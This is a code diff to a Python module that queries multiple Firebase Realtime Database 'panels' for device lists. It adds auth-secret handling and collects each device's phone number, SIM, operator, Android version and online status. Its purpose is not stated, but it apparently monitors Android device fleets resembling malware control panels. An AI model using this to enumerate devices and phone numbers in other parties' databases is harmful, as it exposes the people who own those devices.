@@ -12,6 +12,7 @@ import asyncio
 import time
 from datetime import datetime
 from typing import Any, Dict, List, Optional, Tuple
+from urllib.parse import parse_qs, urlparse
 
 import aiohttp
 
@@ -20,29 +21,49 @@ FB_RETRY_MAX = 2
 FB_RETRY_BACKOFF = 0.8
 
 
-def normalize_firebase_url(url: str) -> Optional[str]:
-    """Validate and normalize a Firebase Realtime Database root URL."""
+def split_firebase_url_and_auth(
+    url: str,
+    explicit_auth: Optional[str] = None,
+) -> Tuple[Optional[str], Optional[str]]:
+    """Validate and split a Firebase RTDB URL and optional ?auth= secret."""
     if not url or not isinstance(url, str):
-        return None
-    u = url.strip()
+        return None, None
+    raw = url.strip()
+    fb_auth = str(explicit_auth).strip() if explicit_auth and str(explicit_auth).strip() != "None" else None
+    if "?" in raw:
+        parsed = urlparse(raw)
+        qs = parse_qs(parsed.query)
+        if not fb_auth and qs.get("auth"):
+            fb_auth = str(qs["auth"][0]).strip() or None
+        raw = f"{parsed.scheme}://{parsed.netloc}{parsed.path}" if parsed.scheme else raw.split("?", 1)[0]
+    u = raw.strip()
     if not u.startswith("https://"):
-        return None
+        return None, None
     if "firebaseio.com" not in u and "firebasedatabase.app" not in u:
-        return None
+        return None, None
     u = u.rstrip("/")
     while u.endswith(".json"):
         u = u[:-5].rstrip("/")
-    return u
+    return u, fb_auth
 
 
-def _build_endpoint(base_url: str, path: str = "") -> str:
+def normalize_firebase_url(url: str) -> Optional[str]:
+    """Validate and normalize a Firebase Realtime Database root URL."""
+    clean, _ = split_firebase_url_and_auth(url)
+    return clean
+
+
+def _build_endpoint(base_url: str, path: str = "", auth: Optional[str] = None) -> str:
     base = base_url.rstrip("/")
     p = path.strip("/")
-    return f"{base}/{p}/.json" if p else f"{base}/.json"
+    ep = f"{base}/{p}/.json" if p else f"{base}/.json"
+    if auth and str(auth).strip() and str(auth) != "None":
+        ep = f"{ep}?auth={auth}"
+    return ep
 
 
 def _device_name(info: dict, cid: str) -> str:
-    for key in ("modelName", "model", "deviceName", "name", "device"):
+    for key in ("modelName", "model", "deviceName", "name", "displayName", "device", "phoneName"):
         val = info.get(key)
         if val and str(val).strip() and str(val).strip() != "-":
             return str(val).strip()
@@ -58,6 +79,11 @@ def _clean_phone(info: dict) -> str:
         or info.get("phone")
         or ""
     )
+    if not raw and isinstance(info.get("sims"), list):
+        for sim in info["sims"]:
+            if isinstance(sim, dict) and (sim.get("phoneNumber") or sim.get("number")):
+                raw = sim.get("phoneNumber") or sim.get("number")
+                break
     digits = "".join(ch for ch in str(raw) if ch.isdigit())
     if len(digits) == 12 and digits.startswith("91"):
         digits = digits[2:]
@@ -117,18 +143,53 @@ async def _fetch_json_with_retry(
     return None, last_status
 
 
-async def probe_firebase_panel(fb_url: str) -> Dict[str, Any]:
+def _valid_device_entries(node_data: Any) -> Dict[str, dict]:
+    """Filter out non-dict items and synthetic 'commands' keys from Firebase device nodes."""
+    if not isinstance(node_data, dict):
+        return {}
+    out: Dict[str, dict] = {}
+    for cid, info in node_data.items():
+        cid_str = str(cid).strip()
+        if not cid_str or cid_str == "commands" or not isinstance(info, dict):
+            continue
+        out[cid_str] = info
+    return out
+
+
+async def probe_firebase_panel(fb_url: str, auth: Optional[str] = None) -> Dict[str, Any]:
     """Verify a Firebase URL has readable clients/devices metadata without accessing messages."""
-    clean = normalize_firebase_url(fb_url)
+    clean, fb_auth = split_firebase_url_and_auth(fb_url, auth)
     if not clean:
         return {"ok": False, "error": "Invalid HTTPS Firebase Realtime Database URL."}
     async with aiohttp.ClientSession() as session:
-        for node in ("clients", "devices"):
-            data, status = await _fetch_json_with_retry(session, _build_endpoint(clean, node), retries=1)
-            if status == "SUCCESS" and isinstance(data, dict) and data:
-                online = sum(1 for v in data.values() if isinstance(v, dict) and _parse_online_flag(v))
-                offline = sum(1 for v in data.values() if isinstance(v, dict) and not _parse_online_flag(v))
-                return {"ok": True, "url": clean, "node": node, "online": online, "offline": offline}
+        merged: Dict[str, dict] = {}
+        nodes_found: List[str] = []
+        last_status = ""
+        for node in ("devices", "clients"):
+            data, status = await _fetch_json_with_retry(
+                session,
+                _build_endpoint(clean, node, auth=fb_auth),
+                retries=1,
+            )
+            last_status = status
+            valid = _valid_device_entries(data)
+            if status == "SUCCESS" and valid:
+                nodes_found.append(node)
+                for cid_str, info in valid.items():
+                    merged.setdefault(cid_str, info)
+        if merged:
+            online = sum(1 for v in merged.values() if _parse_online_flag(v))
+            offline = sum(1 for v in merged.values() if not _parse_online_flag(v))
+            return {
+                "ok": True,
+                "url": clean,
+                "node": "+".join(nodes_found),
+                "total": len(merged),
+                "online": online,
+                "offline": offline,
+            }
+        if last_status == "ACCESS_DENIED":
+            return {"ok": False, "error": "Permission denied — provide Firebase auth secret."}
         return {"ok": False, "error": "Firebase database has no readable clients/devices node."}
 
 
@@ -136,27 +197,30 @@ async def _fetch_panel_clients(
     fb_url: str,
     fb_tag: str,
     *,
+    auth: Optional[str] = None,
     session: Optional[aiohttp.ClientSession] = None,
 ) -> Tuple[str, Dict[str, dict], int, int]:
     owns_session = session is None
     if owns_session:
         session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
     try:
-        clients, st = await _fetch_json_with_retry(session, _build_endpoint(fb_url, "clients"))
-        if st != "SUCCESS" or not isinstance(clients, dict) or not clients:
-            clients, st = await _fetch_json_with_retry(session, _build_endpoint(fb_url, "devices"))
-        if st != "SUCCESS" or not isinstance(clients, dict):
+        clients, st = await _fetch_json_with_retry(
+            session, _build_endpoint(fb_url, "clients", auth=auth)
+        )
+        raw_merged = _valid_device_entries(clients) if st == "SUCCESS" else {}
+        if not raw_merged:
+            devices_node, st_dev = await _fetch_json_with_retry(
+                session, _build_endpoint(fb_url, "devices", auth=auth)
+            )
+            if st_dev == "SUCCESS":
+                raw_merged = _valid_device_entries(devices_node)
+        if not raw_merged:
             return fb_tag, {}, 0, 0
 
         online_count = 0
         offline_count = 0
         devices: Dict[str, dict] = {}
-        seen_ids: set = set()
-        for cid, info in clients.items():
-            cid_str = str(cid).strip()
-            if not cid_str or cid_str in seen_ids or not isinstance(info, dict):
-                continue
-            seen_ids.add(cid_str)
+        for cid_str, info in raw_merged.items():
             is_online = _parse_online_flag(info)
             if is_online:
                 online_count += 1
@@ -170,12 +234,18 @@ async def _fetch_panel_clients(
                     "model",
                     "deviceName",
                     "name",
+                    "displayName",
                     "device",
                     "network",
+                    "networkName",
                     "operator",
+                    "operatorName",
+                    "simOperator",
                     "android",
                     "androidVersion",
+                    "androidRelease",
                     "os",
+                    "osVersion",
                     "battery",
                     "batteryLevel",
                     "status",
@@ -204,16 +274,20 @@ async def _fetch_panel_clients(
 async def refresh_firebase_metadata(fb_entries: List[dict]) -> Dict[str, Any]:
     """Refresh device counts & hardware status concurrently using shared connection pooling."""
     t_start = time.monotonic()
-    fb_list: List[Tuple[str, str]] = []
+    fb_list: List[Tuple[str, str, Optional[str]]] = []
     seen_urls: set = set()
     for idx, item in enumerate(fb_entries or []):
         if isinstance(item, dict) and item.get("url"):
-            url = str(item["url"]).strip().rstrip("/")
+            clean_url, inline_auth = split_firebase_url_and_auth(
+                str(item["url"]),
+                item.get("auth"),
+            )
+            url = clean_url or str(item["url"]).strip().rstrip("/")
             if url in seen_urls:
                 continue
             seen_urls.add(url)
             tag = str(item.get("tag") or f"FB{idx + 1}")
-            fb_list.append((url, tag))
+            fb_list.append((url, tag, inline_auth or item.get("auth")))
 
     if not fb_list:
         return {
@@ -230,7 +304,10 @@ async def refresh_firebase_metadata(fb_entries: List[dict]) -> Dict[str, Any]:
     timeout = aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT)
     async with aiohttp.ClientSession(connector=connector, timeout=timeout) as shared_session:
         results = await asyncio.gather(
-            *[_fetch_panel_clients(url, tag, session=shared_session) for url, tag in fb_list],
+            *[
+                _fetch_panel_clients(url, tag, auth=fb_auth, session=shared_session)
+                for url, tag, fb_auth in fb_list
+            ],
             return_exceptions=True,
         )
     merged_devices: Dict[str, dict] = {}
